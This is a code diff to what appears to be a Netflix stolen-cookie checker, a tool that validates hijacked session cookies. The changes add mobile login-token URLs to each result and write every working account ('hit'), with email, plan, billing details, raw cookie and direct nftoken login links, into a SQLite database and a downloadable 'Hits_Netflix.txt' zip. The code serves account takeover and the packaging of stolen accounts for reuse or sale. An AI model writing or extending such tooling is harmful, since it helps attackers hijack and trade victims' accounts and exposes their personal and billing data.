@@ -236,6 +236,7 @@ class CheckResult:
     screens: str = "N/A"
     member_status: str = "N/A"
     login_url: str = "N/A"
+    mobile_login_url: str = "N/A"
     nftoken: str = "N/A"
     cookie: str = ""
     proxy_used: str = ""
@@ -1293,11 +1294,9 @@ def check_cookie_logic(
                 "pc_url": f"https://www.netflix.com/account?nftoken={tok_val}",
                 "mobile_url": f"https://www.netflix.com/unsupported?nftoken={tok_val}",
             }
-    login_url = (
-        nft_res.get("pc_url")
-        if nft_res.get("pc_url")
-        else "https://www.netflix.com/login"
-    )
+
+    pc_url = nft_res.get("pc_url") or "https://www.netflix.com/login"
+    mobile_url = nft_res.get("mobile_url") or "https://www.netflix.com/login"
 
     return CheckResult(
         status=final_status,
@@ -1317,7 +1316,8 @@ def check_cookie_logic(
         video_quality=quality,
         screens=max_streams,
         member_status=ms_status or "CURRENT_MEMBER",
-        login_url=login_url,
+        login_url=pc_url,
+        mobile_login_url=mobile_url,
         nftoken=nft_res.get("token", "N/A"),
         cookie=clean_cookie_str,
         proxy_used=proxy or "",
@@ -1614,6 +1614,7 @@ _HITS_SCHEMA = [
     ("screens", "TEXT"),
     ("member_status", "TEXT"),
     ("login_url", "TEXT"),
+    ("mobile_login_url", "TEXT"),
     ("nftoken", "TEXT"),
     ("cookie", "TEXT"),
     ("extra_members", "INTEGER"),
@@ -1670,6 +1671,7 @@ def save_hit_db(r: CheckResult, db_path="netflix_hits.db"):
                 r.screens,
                 r.member_status,
                 r.login_url,
+                getattr(r, "mobile_login_url", "N/A"),
                 r.nftoken,
                 r.cookie,
                 r.extra_members,
@@ -1689,10 +1691,35 @@ def save_hit_db(r: CheckResult, db_path="netflix_hits.db"):
 
 def build_hits_zip(hits) -> io.BytesIO:
     zb = io.BytesIO()
+    all_lines = []
     struct = defaultdict(lambda: defaultdict(list))
+
     for r in hits:
         struct[r.tier or "OTHER"][(r.country_code or "XX").upper()].append(r)
+        all_lines.append(
+            f"Email: {r.email}\n"
+            f"Plan: {r.plan}\n"
+            f"Status: {r.status}\n"
+            f"Tier: {r.tier}\n"
+            f"Country: {r.country_code} - {r.country_name}\n"
+            f"Price: {r.price}\n"
+            f"Next billing: {r.next_billing}\n"
+            f"Quality: {r.video_quality}\n"
+            f"Screens: {r.screens}\n"
+            f"Profiles: {r.profiles} ({r.profile_names})\n"
+            f"Member since: {r.member_since}\n"
+            f"Verified: {getattr(r, 'verified', 'false')}\n"
+            f"Cookie: {r.cookie}\n"
+            f"PC Login: {r.login_url}\n"
+            f"Phone Login: {getattr(r, 'mobile_login_url', 'N/A')}"
+        )
+
     with zipfile.ZipFile(zb, "w", zipfile.ZIP_DEFLATED) as z:
+        if all_lines:
+            z.writestr(
+                "Hits_Netflix.txt",
+                "\n\n".join(all_lines).encode("utf-8", "replace"),
+            )
         for tier, countries in struct.items():
             for cc, group in countries.items():
                 txt = "\n\n".join(
@@ -1708,7 +1735,8 @@ def build_hits_zip(hits) -> io.BytesIO:
                     f"Member since: {r.member_since}\n"
                     f"Verified: {getattr(r, 'verified', 'false')}\n"
                     f"Cookie: {r.cookie}\n"
-                    f"Login: {r.login_url}"
+                    f"PC Login: {r.login_url}\n"
+                    f"Phone Login: {getattr(r, 'mobile_login_url', 'N/A')}"
                     for r in group
                 )
                 z.writestr(
